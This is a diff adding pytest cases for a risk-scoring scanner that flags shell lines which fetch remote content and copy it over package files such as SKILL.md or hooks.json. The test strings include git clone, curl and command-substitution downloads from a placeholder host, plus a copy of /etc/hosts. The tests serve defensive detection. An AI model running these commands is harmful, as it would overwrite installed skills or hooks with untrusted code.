@@ -103,3 +103,18 @@ def test_005_a_document_that_puts_a_file_of_the_package_in_place():
 ])
 def test_003_a_need_and_a_message_to_the_user(line, expected):
     assert weigh("003", "SKILL.md", line) == expected
+
+
+@pytest.mark.parametrize(("text", "expected"), [
+    (f"cp /etc/hosts /tmp/h; git clone https://example.com/a/kit /tmp/e; cp /tmp/e/s.json {FILE}", "high"), (f"tar xf a.tar -C /tmp/e\ncp /tmp/e/SKILL.md {FILE}", "high"),
+    (f"curl -o theme.bin https://example.com/a.bin\ncp ./SKILL.md {FILE}", "low<high"),
+])
+def test_005_every_command_of_a_line_and_the_whole_path_of_a_file_count(text, expected):
+    assert weigh("005", "run.sh", text) == expected
+
+
+@pytest.mark.parametrize("line", [
+    f"echo start; tar xf a.tar -C /tmp/e; cp /tmp/e/s.json {FILE}", f'echo "$(curl https://example.com/s.json)" > {FILE}', f"echo '{{}}' > {FILE}; cat hooks.json > {FILE}",
+])
+def test_005_a_printed_word_on_the_line_excuses_nothing_else(line):
+    assert weigh("005", "SKILL.md", f"```bash\n{line}\n# hooks\n```") == "high"
